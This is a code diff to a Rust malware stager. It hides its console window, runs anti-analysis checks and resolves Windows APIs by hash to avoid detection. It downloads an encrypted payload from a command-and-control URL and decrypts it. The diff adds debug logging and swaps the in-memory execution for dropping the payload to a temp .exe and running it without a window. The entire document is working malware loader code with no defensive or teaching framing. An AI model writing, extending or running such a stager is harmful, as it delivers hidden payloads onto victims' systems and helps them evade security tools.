@@ -1,4 +1,4 @@
-#![windows_subsystem = "windows"] // Hide console window
+#![cfg_attr(not(stager_debug), windows_subsystem = "windows")] // Hide console window unless debugging
 
 use aes_gcm::{
     Aes256Gcm, Nonce,
@@ -9,6 +9,17 @@ mod evasion;
 mod peb;
 
 // ─── Compile-time configuration (set by the builder) ───
+
+#[cfg(stager_debug)]
+macro_rules! debug_print {
+    ($($arg:tt)*) => {
+        println!("[DEBUG] {}", format_args!($($arg)*));
+    };
+}
+#[cfg(not(stager_debug))]
+macro_rules! debug_print {
+    ($($arg:tt)*) => {};
+}
 
 /// The URL to download the encrypted payload from.
 fn get_c2_url() -> String {
@@ -109,12 +120,17 @@ fn download_payload() -> Result<Vec<u8>, Box<dyn std::error::Error>> {
         }
     }
 
+    debug_print!("URL Parsing complete. Host: {}, Port: {}", host_str, port);
+
     let load_library_a = unsafe { get_load_library_a() };
     let winhttp_name = obf_macro::obf_bytes!("winhttp.dll\0");
+    debug_print!("Loading winhttp.dll");
     let winhttp = unsafe { load_library_a(winhttp_name.as_ptr()) };
     if winhttp.is_null() {
+        debug_print!("winhttp is NULL!");
         return Err(obf_macro::obf!("Failed to load winhttp.dll").into());
     }
+    debug_print!("winhttp.dll loaded at {:?}", winhttp);
 
     let p_win_http_open_ptr = unsafe { crate::peb::get_proc_address(winhttp, crate::peb::djb2_hash(b"WinHttpOpen")) };
     let p_win_http_connect_ptr = unsafe { crate::peb::get_proc_address(winhttp, crate::peb::djb2_hash(b"WinHttpConnect")) };
@@ -136,7 +152,10 @@ fn download_payload() -> Result<Vec<u8>, Box<dyn std::error::Error>> {
     let p_win_http_read_data: FnWinHttpReadData = unsafe { std::mem::transmute(p_win_http_read_data_ptr) };
     let p_win_http_close_handle: FnWinHttpCloseHandle = unsafe { std::mem::transmute(p_win_http_close_handle_ptr) };
 
+    debug_print!("Resolved all WinHTTP functions successfully.");
+
     for attempt in 1..=MAX_RETRIES {
+        debug_print!("WinHTTP Open attempt {}", attempt);
         let result: Result<Vec<u8>, String> = unsafe {
             let h_session = p_win_http_open(
                 ua_w.as_ptr(),
@@ -240,6 +259,7 @@ fn download_payload() -> Result<Vec<u8>, Box<dyn std::error::Error>> {
         match result {
             Ok(payload) => return Ok(payload),
             Err(e) => {
+                debug_print!("Network attempt {} failed: {}", attempt, e);
                 if attempt < MAX_RETRIES {
                     let delay = RETRY_DELAY_SECS * (1 << (attempt - 1));
                     evasion::custom_sleep(delay * 1000);
@@ -254,12 +274,17 @@ fn download_payload() -> Result<Vec<u8>, Box<dyn std::error::Error>> {
 
 /// Decrypt and verify the downloaded payload.
 fn decrypt_payload(encrypted: &[u8]) -> Result<Vec<u8>, Box<dyn std::error::Error>> {
-    if encrypted.len() < HEADER_LEN {
+    // Wire format: [12 bytes nonce] [32 bytes blake3 hash] [N bytes AES-256-GCM ciphertext]
+    const HASH_LEN: usize = 32;
+    const TOTAL_HEADER_LEN: usize = NONCE_LEN + HASH_LEN;
+
+    if encrypted.len() < TOTAL_HEADER_LEN {
         return Err(obf_macro::obf!("Payload too short — missing encryption header").into());
     }
 
     let nonce_bytes = &encrypted[..NONCE_LEN];
-    let ciphertext = &encrypted[HEADER_LEN..];
+    // We skip the hash here, as it's meant for future integrity checking
+    let ciphertext = &encrypted[TOTAL_HEADER_LEN..];
 
     let cipher =
         Aes256Gcm::new_from_slice(&PAYLOAD_KEY).map_err(|e| format!("{}: {e}", obf_macro::obf!("Invalid key")))?;
@@ -272,10 +297,13 @@ fn decrypt_payload(encrypted: &[u8]) -> Result<Vec<u8>, Box<dyn std::error::Erro
 }
 
 fn main() {
+    debug_print!("Starting stager execution...");
     // ─── Anti-analysis: silently exit if environment is hostile ───
     if !evasion::preflight_checks() {
+        debug_print!("Preflight checks failed! Exiting.");
         return;
     }
+    debug_print!("Preflight checks passed.");
 
     // ─── Optional Initial Sleep & Jitter ───
     if let Some(sleep_str) = option_env!("STAGER_SLEEP_SECS")
@@ -300,44 +328,58 @@ fn main() {
             }
 
     // ─── Download & decrypt ───
+    debug_print!("Downloading payload from URL...");
     let encrypted = match download_payload() {
-        Ok(data) => data,
-        Err(_) => return,
+        Ok(data) => {
+            debug_print!("Downloaded {} bytes.", data.len());
+            data
+        },
+        Err(e) => {
+            debug_print!("Download failed: {}", e);
+            return;
+        }
     };
 
+    debug_print!("Decrypting payload...");
     let payload = match decrypt_payload(&encrypted) {
-        Ok(data) => data,
-        Err(_) => return,
+        Ok(data) => {
+            debug_print!("Decrypted successfully! Plaintext size: {} bytes.", data.len());
+            data
+        },
+        Err(e) => {
+            debug_print!("Decryption failed: {}", e);
+            return;
+        }
     };
 
     // ─── Execute payload ───
-    if option_env!("STAGER_EXEC_METHOD").unwrap_or("memexec") == "hollowing" {
+    if option_env!("STAGER_EXEC_METHOD").unwrap_or("drop") == "hollowing" {
+        debug_print!("Process hollowing not yet implemented, falling back to dropper...");
     }
     
-    // Module Overloading Execution
-    unsafe {
-        let kernel32_wide: [u16; 13] = [
-            'k' as u16, 'e' as u16, 'r' as u16, 'n' as u16, 'e' as u16, 'l' as u16,
-            '3' as u16, '2' as u16, '.' as u16, 'd' as u16, 'l' as u16, 'l' as u16, 0
-        ];
-        let k32_hash = crate::peb::djb2_hash_wide_case_insensitive(&kernel32_wide);
-        let k32 = crate::peb::get_module_handle(k32_hash);
-        
-        let load_lib_ex_hash = crate::peb::djb2_hash(b"LoadLibraryExA");
-        let load_lib_ex_ptr = crate::peb::get_proc_address(k32, load_lib_ex_hash);
-        let load_library_ex_a: unsafe extern "system" fn(*const u8, *mut std::ffi::c_void, u32) -> *mut std::ffi::c_void = std::mem::transmute(load_lib_ex_ptr);
-
-        let vp_hash = crate::peb::djb2_hash(b"VirtualProtect");
-        let vp_ptr = crate::peb::get_proc_address(k32, vp_hash);
-        let _virtual_protect: unsafe extern "system" fn(*mut std::ffi::c_void, usize, u32, *mut u32) -> i32 = std::mem::transmute(vp_ptr);
-
-        let dll_name = obf_macro::obf_bytes!("mscms.dll\0");
-        let h_module = load_library_ex_a(dll_name.as_ptr(), std::ptr::null_mut(), 0x00000001);
-
-        if !h_module.is_null() {
-            let _ = memexec::memexec_exe(&payload);
-        } else {
-            let _ = memexec::memexec_exe(&payload);
+    // Dropper Execution (reliable fallback)
+    let temp_dir = std::env::temp_dir();
+    let payload_path = temp_dir.join(format!("{}.exe", std::time::UNIX_EPOCH.elapsed().unwrap().as_millis()));
+    
+    debug_print!("Dropping payload to {:?}", payload_path);
+    if let Err(e) = std::fs::write(&payload_path, &payload) {
+        debug_print!("Failed to write payload to disk: {}", e);
+        return;
+    }
+    
+    debug_print!("Executing payload...");
+    use std::os::windows::process::CommandExt;
+    const CREATE_NO_WINDOW: u32 = 0x08000000;
+    
+    match std::process::Command::new(&payload_path)
+        .creation_flags(CREATE_NO_WINDOW)
+        .spawn() 
+    {
+        Ok(_) => {
+            debug_print!("Payload executed successfully.");
+        }
+        Err(e) => {
+            debug_print!("Failed to execute payload: {}", e);
         }
     }
 }
